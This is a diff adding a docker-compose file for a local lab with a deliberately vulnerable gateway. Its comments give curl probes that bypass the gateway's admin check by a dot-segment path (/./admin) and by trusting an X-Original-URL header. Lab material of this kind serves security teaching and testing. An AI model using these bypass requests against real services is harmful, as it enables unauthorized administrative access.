@@ -1,0 +1,27 @@
+# Lab: authentication bypass boundary probes
+# Scope: local lab only. The gateway below is deliberately broken; bind to
+# localhost and never expose it.
+#
+# Fastest path -- the POC embeds the vulnerable gateway in-process:
+#   python3 v5-poc/authentication-bypass-methods-poc.py
+#   -> VERDICT: 4 of 6 probes bypass the enforcement boundary (exit 1)
+#
+# Standalone variant (same handler, always-on service):
+#   docker compose -f v5-lab/authentication-bypass-methods-lab.yml up -d
+#   curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:5001/admin
+#   -> 403
+#   curl -s -o /dev/null -w "%{http_code}\n" --path-as-is http://127.0.0.1:5001/./admin
+#   -> 200   (dot-segment bypass; --path-as-is stops curl normalizing)
+#   curl -s --path-as-is http://127.0.0.1:5001/health -H "X-Original-URL: /admin"
+#   -> {"admin": true, ...}  (header-trust bypass)
+#
+# Budget: under 5 minutes.
+services:
+  vuln-gateway:
+    image: python:3.12-alpine
+    working_dir: /app
+    volumes:
+      - ./authentication-bypass-methods-app:/app:ro
+    command: python app.py
+    ports:
+      - "127.0.0.1:5001:5001"
